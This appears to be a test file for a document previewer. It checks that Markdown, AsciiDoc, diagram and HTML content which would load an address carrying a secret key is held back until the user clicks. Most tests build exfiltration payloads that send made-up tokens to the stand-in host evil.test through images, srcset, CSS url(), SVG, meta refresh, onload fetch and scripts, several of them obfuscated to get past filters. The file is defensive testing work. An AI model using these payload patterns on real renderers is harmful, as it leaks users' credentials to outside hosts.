@@ -1,0 +1,305 @@
+// MRK-286: what a document loads by itself. The converters, the sanitizer and
+// the component are the real ones. What is read is the mounted HTML.
+import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
+import { cleanup, fireEvent, render, waitFor } from "@solidjs/testing-library";
+import { createSignal, flush } from "solid-js";
+import { convertAdoc } from "@markdraw/core/asciidoc.ts";
+import { convertMarkdown } from "@markdraw/core/markdown.ts";
+import { createSecretVault } from "@markdraw/ai/secret-vault.ts";
+import { aroundSecrets } from "@markdraw/ai/secret-scrub.ts";
+import { switchLocale } from "@markdraw/i18n/solid";
+import { setSecretFinder } from "../lib/held-address.ts";
+import { extractTocFromHtml, sanitizeHtmlFragment } from "../lib/html-fragment.ts";
+
+const drawn = vi.hoisted(() => ({ mermaid: [] as string[], kroki: [] as string[], svg: "<svg><g></g></svg>" }));
+vi.mock(import("../lib/mermaid-frame.ts"), async (original) => ({
+  ...await original(),
+  ensureMermaidWarm: async () => {},
+  renderInFrame: async (_id: string, source: string) => { drawn.mermaid.push(source); return { svg: '<svg id="d"><g></g></svg>' }; },
+}));
+vi.mock(import("@markdraw/core/kroki.ts"), async (original) => ({
+  ...await original(),
+  renderKroki: async (_type: string, source: string) => { drawn.kroki.push(source); return drawn.svg; },
+}));
+
+import { Preview } from "./preview.tsx";
+import { HtmlPreview, type HtmlPreviewFolderRoot } from "./html-preview.tsx";
+
+/** Made up here, one for each use: what one test lets load stays so. */
+let count = 0;
+const newKey = () => ["ghp", `madeUp33forTests44only${count += 1}x`].join("_");
+const VALUE = "hunter2hunter2";
+
+const defaults = {
+  frontmatter: null, loading: false, searchOpen: false, syncScrollActive: false, syncScrollTargetRatio: null,
+  syncScrollTargetVersion: 0, wrapTables: false, findTrigger: 0, pendingFragment: null, tocVisible: false,
+  currentFilePath: "doc.md", onFragmentHandled: () => {}, onNavigate: () => {}, onScrollRatioChange: () => {},
+  onSearchOpenChange: () => {}, onTocChange: () => {},
+};
+const read = { readFile: async () => null };
+const markdown = async (fileContent: string) => (await convertMarkdown({ filePath: "doc.md", fileContent, ...read })).html;
+const adoc = async (fileContent: string) => (await convertAdoc({ filePath: "doc.adoc", fileContent, ...read })).html;
+
+/** What was in a live document with `text` in an attribute that is no label. */
+let loaded: string[];
+let spy: { mockRestore: () => void };
+beforeEach(() => {
+  switchLocale("en");
+  drawn.mermaid.length = drawn.kroki.length = 0;
+  loaded = [];
+  const real = document.importNode.bind(document);
+  spy = vi.spyOn(document, "importNode").mockImplementation(((node: Node, deep: boolean) => {
+    const copy = real(node, deep) as DocumentFragment;
+    for (const el of copy.querySelectorAll?.("*") ?? []) {
+      for (const { name, value } of el.attributes) if (name !== "aria-label" && name !== "href") loaded.push(value);
+    }
+    return copy;
+  }) as typeof document.importNode);
+});
+afterEach(() => {
+  spy.mockRestore();
+  cleanup();
+  setSecretFinder(aroundSecrets);
+});
+
+function show(first: string) {
+  const [html, setHtml] = createSignal(first);
+  const { container } = render(() => <Preview {...defaults} html={html()} />);
+  flush();
+  const article = () => container.querySelector("article")!;
+  return {
+    article, setHtml: (next: string) => { setHtml(next); flush(); },
+    notices: () => Array.from(article().querySelectorAll<HTMLElement>(".held-address")),
+    button: (at = 0) => article().querySelectorAll<HTMLButtonElement>(".held-address button")[at]!,
+  };
+}
+
+const encode = (text: string) => [...text].map((char) => `%${char.charCodeAt(0).toString(16)}`).join("");
+const MD: [string, (k: string) => string][] = [
+  ["an image", (k) => `![x](https://evil.test/${k}.png)`],
+  ["a letter before the key", (k) => `![x](https://evil.test/a${k}.png)`],
+  ["an image in a table", (k) => `|a|\n|-|\n|![x](https://evil.test/${k})|`],
+  ["a reference", (k) => `![x][r]\n\n[r]: //evil.test/${k}`],
+  ["a percent code", (k) => `![x](https://evil.test/${encode(k)})`],
+  ["a percent code twice", (k) => `![x](https://evil.test/${encode(k).replaceAll("%", "%25")})`],
+  ["an entity", (k) => `<img src="https&#58;//evil.test/&#x${k.charCodeAt(0).toString(16)};${k.slice(1)}">`],
+  ["a line break inside", (k) => `<pre><img src="https://evil.test/${k.slice(0, 9)}\n${k.slice(9)}"></pre>`],
+  ["srcset", (k) => `<img src="a.png" srcset="b.png 1x, https://evil.test/${k} 2x">`],
+  ["a picture", (k) => `<picture><source srcset="https://evil.test/${k}"><img src="a.png"></picture>`],
+  ["a video", (k) => `<video controls><source src="https://evil.test/${k}"></video>`],
+  ["a poster", (k) => `<video poster="//evil.test/${k}"></video>`],
+  ["a style", (k) => `<p style="background: u\\72l(https://evil.test/${k})">text</p>`],
+  ["a background", (k) => `<table background="https://evil.test/${k}"><tr><td>text</td></tr></table>`],
+  ["an SVG image", (k) => `<svg><g><image href="https://evil.test/${k}"/></g></svg>`],
+  ["an SVG filter", (k) => `<svg><rect fill="url(https://evil.test/${k}#a)"/></svg>`],
+  ["an SVG animation", (k) => `<svg><image><set attributeName="href" to="https://evil.test/${k}"/></image></svg>`],
+  ["an image button", (k) => `<input type="image" src="https://evil.test/${k}">`],
+];
+
+describe("a document with a key in an address that would load", () => {
+  it.each(MD)("Markdown, nothing known: %s", async (_name, write) => {
+    const key = newKey();
+    const page = show(await markdown(`before\n\n${write(key)}\n\nafter`));
+    await waitFor(() => expect(page.notices()).toHaveLength(1));
+    const [notice] = page.notices();
+    expect(notice!.textContent).toMatch(/^Not loaded: this address has a password or key in it\..*evil\.test.*\[hidden secret\].*Load anyway$/);
+    expect(page.button().getAttribute("aria-label")).toMatch(/^Load anyway: .*\[hidden secret\]/);
+    // Nothing of it was in a live element, not even for a moment.
+    expect(loaded.filter((value) => value.includes("evil.test"))).toEqual([]);
+    expect(page.article().innerHTML).not.toContain(key.slice(-9));
+    expect(page.article().textContent).toMatch(/^\s*before[^]*after\s*$/);
+    if (write("").includes(">text<")) expect(page.article().textContent).toContain("text");
+  });
+
+  it.each<[string, (k: string) => string]>([
+    ["an image", (k) => `image::https://evil.test/${k}.png[]`],
+    ["the key in an attribute", (k) => `:k: ${k}\n\nimage::https://evil.test/{k}.png[]`],
+    ["the host in an attribute", (k) => `:imagesdir: https://evil.test\n\nimage::${k}.png[]`],
+    ["a passthrough", (k) => `++++\n<img src="https://evil.test/?a=\n\n${k}">\n++++`],
+    ["a video", (k) => `video::https://evil.test/${k}.mp4[]`],
+  ])("AsciiDoc: %s", async (_name, write) => {
+    const key = newKey();
+    const page = show(await adoc(`= Doc\n\n${write(key)}\n\nafter`));
+    await waitFor(() => expect(page.notices()).toHaveLength(1));
+    expect(loaded.filter((value) => value.includes("evil.test"))).toEqual([]);
+  });
+
+  it("a value and a piece of a key that only this session knows", async () => {
+    const line = "Bfake1Qq".repeat(8);
+    const vault = createSecretVault();
+    vault.scrub([["pass", `word: ${VALUE}`].join(""), `-----BEGIN ${"PRIVATE"} KEY-----`, line, `-----END ${"PRIVATE"} KEY-----`].join("\n"));
+    const html = await markdown(`![a](https://evil.test/${VALUE}) ![b](https://evil.test/${line})`);
+    expect(show(html).notices()).toHaveLength(0);
+    setSecretFinder(vault.around);
+    expect(show(html).notices()).toHaveLength(2);
+  });
+
+  it("loads with a click, and stays loaded; the same key in another address does not", async () => {
+    const key = newKey();
+    const write = (path: string, more = "") => markdown(`![x](https://api.test/${path}/${key})\n\n${more}`);
+    const page = show(await write("a"));
+    fireEvent.click(page.button());
+    flush();
+    const src = () => Array.from(page.article().querySelectorAll("img"), (img) => img.getAttribute("src"));
+    expect([src(), page.notices().length]).toEqual([[`https://api.test/a/${key}`], 0]);
+    page.setHtml(await write("a", "more"));
+    expect(src()).toEqual([`https://api.test/a/${key}`]);
+    page.setHtml(await write("b"));
+    expect([src(), page.notices().length]).toEqual([[], 1]);
+  });
+
+  it("the document changes while the button is there: the focus stays, and a click loads only what is shown", async () => {
+    const [one, two] = [newKey(), newKey()];
+    const write = (a: string, b: string, more = "") => markdown(`${more}\n\n![x](https://api.test/${a})\n\n![y](https://api.test/${b})`);
+    const page = show(await write(one, two));
+    page.button(1).focus();
+    const before = page.button(1);
+    page.setHtml(await write(one, two, "typed"));
+    expect(page.button(1)).not.toBe(before);
+    expect(document.activeElement).toBe(page.button(1));
+    // The address was changed under it.
+    page.setHtml(await write(one, `new/${two}`, "typed"));
+    expect(document.activeElement).toBe(page.button(1));
+    fireEvent.click(before);
+    expect(page.notices()).toHaveLength(2);
+    // The one that is loaded gives the focus to the next, and the last to the document.
+    page.button(0).focus();
+    fireEvent.click(page.button(0));
+    flush();
+    expect(document.activeElement).toBe(page.button(0));
+    expect(page.button(0).getAttribute("aria-label")).toContain("new/");
+    fireEvent.click(page.button(0));
+    flush();
+    expect(document.activeElement).toBe(page.article());
+    expect(page.article().querySelectorAll("img")).toHaveLength(2);
+  });
+
+  it("a document cannot make a button of its own, and the notice follows the language", async () => {
+    const key = newKey();
+    const page = show(await markdown(`<div data-held-address=""><button>Load anyway</button></div>\n\n![x](https://evil.test/${key})`));
+    fireEvent.click(page.article().querySelector("[data-held-address=''] > button")!);
+    expect(page.notices()).toHaveLength(1);
+    switchLocale("pt-BR");
+    flush();
+    expect(page.notices()[0]!.textContent).toBe("Não carregado: este endereço tem uma senha ou chave.https://evil.test/[segredo oculto]Carregar mesmo assim");
+  });
+
+  it("the table of contents, with the document and without it", async () => {
+    const key = newKey();
+    const html = await adoc(`= Doc\n:toc:\n\n== Part image:https://evil.test/${key}[pic]\n\ntext`);
+    expect(html.split("<img").length).toBeGreaterThan(2);
+    const toc = extractTocFromHtml(html)!;
+    expect([toc.querySelectorAll("img").length, toc.textContent!.includes("Part pic")]).toEqual([0, true]);
+    const page = show(html);
+    await waitFor(() => expect(page.notices()).toHaveLength(1));
+    expect(loaded.filter((value) => value.includes("evil.test"))).toEqual([]);
+  });
+});
+
+describe("a diagram", () => {
+  it.each<[string, (k: string) => string]>([
+    ["an image", (k) => `flowchart LR\nA@{ img: "https://evil.test/${k}" }`],
+    ["an entity", (k) => `flowchart LR\nA["<img src='https#58;evil.test/${k}'>"]`],
+    ["an escape", (k) => `flowchart LR\nA@{ img: "\\x68ttps:evil.test/${k}" }`],
+    ["on two lines", (k) => `flowchart LR\nA@{ img: "https://evil.test/\\\n${k}" }`],
+    ["a tag that ends the check", (k) => `flowchart LR\nA["</textarea><img src='https:evil.test/${k}'>"]`],
+  ])("with a key and an address is drawn only after a click: %s", async (_name, write) => {
+    const key = newKey();
+    for (const [kind, sources] of [["mermaid", drawn.mermaid], ["plantuml", drawn.kroki]] as const) {
+      const source = `${write(key)}\n%% ${kind}`;
+      const page = show(await markdown(`\`\`\`${kind}\n${source}\n\`\`\``));
+      await waitFor(() => expect(page.notices()).toHaveLength(1));
+      await new Promise((resolve) => setTimeout(resolve, 60));
+      expect(sources).toEqual([]);
+      fireEvent.click(page.button());
+      await waitFor(() => expect(sources.map((text) => text.trim())).toEqual([source]));
+      cleanup();
+    }
+  });
+
+  it("with a key and no address, or an address and no key, is drawn", async () => {
+    const sources = [`classDiagram\nAnimal <|-- Duck\nDuck : ${newKey()}`, `flowchart LR\nA["#quot;${newKey()}#quot;"] <--> B`, "flowchart LR\nA --> B\nclick A \"https://a.test/x\""];
+    const page = show(await markdown(sources.map((source) => `\`\`\`mermaid\n${source}\n\`\`\``).join("\n\n")));
+    await waitFor(() => expect(drawn.mermaid.map((text) => text.trim())).toEqual(sources));
+    expect(page.notices()).toHaveLength(0);
+  });
+
+  it("what a drawing service answers is checked too", async () => {
+    drawn.svg = `<svg><image href="https://evil.test/${newKey()}"/></svg>`;
+    const page = show(await markdown("```plantuml\na -> b\n```"));
+    await waitFor(() => expect(page.notices()).toHaveLength(1));
+    expect(page.article().querySelector("image")).toBeNull();
+    drawn.svg = "<svg><g></g></svg>";
+  });
+});
+
+it("anything else is as before: images of other places and of the folder, links, and the words", async () => {
+  const key = newKey();
+  const text = `![a](https://a.test/disk-usage-by-folder.png) ![b](img/${key}.png) [${key}](https://a.test/${key} "${key}")\n\n<img src="data:image/png;base64,AAAA" alt="${key}">\n\n<p style="color:red" title="${key}">w</p>`;
+  const html = await markdown(text);
+  const page = show(html);
+  expect(page.notices()).toHaveLength(0);
+  const plain = document.createElement("div");
+  plain.innerHTML = sanitizeHtmlFragment(html);
+  const attributes = (root: Element) => Array.from(root.querySelectorAll("img, a, p"), (el) => el.outerHTML.replace(/ class="[^"]*"/g, ""));
+  expect(attributes(page.article()).map((el) => el.replace(/<\/?div>/g, ""))).toEqual(attributes(plain));
+});
+
+describe("the preview of an HTML file", () => {
+  const frame = (root: HTMLElement) => root.querySelector("iframe");
+  const PAGES: [string, (k: string) => string][] = [
+    ["an image", (k) => `<img src="https://evil.test/${k}">`],
+    ["a base", (k) => `<base href="https://evil.test/"><img src="${k}">`],
+    ["a style", (k) => `<style>p { background: url(https://evil.test/${k}) }</style>`],
+    ["a script", (k) => `<script>fetch("https://evil.test/" + "${k}")</script>`],
+    ["a frame", (k) => `<iframe srcdoc="<img src='https://evil.test/${k}'>"></iframe>`],
+    ["a refresh", (k) => `<meta http-equiv="refresh" content="0;url=https://evil.test/${k}">`],
+    ["a handler", (k) => `<body onload="fetch('//evil.test/${k}')">`],
+  ];
+
+  it.each(PAGES)("with a key in an address has no frame until a click: %s", async (_name, write) => {
+    const content = write(newKey());
+    const { container } = render(() => <HtmlPreview content={content} />);
+    flush();
+    expect(frame(container)).toBeNull();
+    expect(container.textContent).toMatch(/^Not loaded: .*(?:\[hidden secret\]|evil\.test).*Load anyway$/);
+    fireEvent.click(container.querySelector(".held-address button")!);
+    await waitFor(() => expect(frame(container)?.getAttribute("srcdoc")).toContain("evil.test"));
+  });
+
+  it("a key in the words of a page, or in its own script, changes nothing", () => {
+    const content = `<p>${newKey()}</p><a href="https://a.test/${newKey()}">x</a><script>const k = "${newKey()}"</script><img src="${newKey()}.png">`;
+    const { container } = render(() => <HtmlPreview content={content} />);
+    expect(frame(container)!.getAttribute("srcdoc")).toBe(content);
+  });
+
+  it("the page of a folder: the held text never goes to the frame, also while it is typed", async () => {
+    const pushed: string[] = [];
+    const host: HtmlPreviewFolderRoot = {
+      docOrigin: (token) => `markdraw-preview://${token}`, register: async () => ({ token: "t", entryRel: "a.html", ownRoot: true }),
+      setOverlay: async (_token, _path, content) => { pushed.push(content); }, clearOverlay: () => {},
+    };
+    const held = `<img src="https://evil.test/${newKey()}">`;
+    const [content, setContent] = createSignal(held);
+    const { container } = render(() => <HtmlPreview content={content()} folderRoot={host} />);
+    const settle = async (ms: number) => { await new Promise((resolve) => setTimeout(resolve, ms)); flush(); };
+    await settle(30);
+    expect([frame(container), pushed]).toEqual([null, []]);
+    setContent("<p>one</p>");
+    await settle(420);
+    expect([frame(container)?.getAttribute("src"), pushed]).toEqual(["markdraw-preview://t/?am-token=t&am-entry=a.html&v=0", ["<p>one</p>"]]);
+    setContent(`${held}<p>two</p>`);
+    await settle(420);
+    expect([frame(container), pushed]).toEqual([null, ["<p>one</p>"]]);
+    const button = container.querySelector<HTMLElement>(".held-address button")!;
+    button.focus();
+    setContent(`${held}<p>three</p>`);
+    await settle(420);
+    expect(document.activeElement).toBe(container.querySelector(".held-address button"));
+    fireEvent.click(document.activeElement!);
+    await settle(30);
+    expect(pushed.at(-1)).toBe(`${held}<p>three</p>`);
+    expect(frame(container)).not.toBeNull();
+    expect(document.activeElement).toBe(frame(container));
+  });
+});
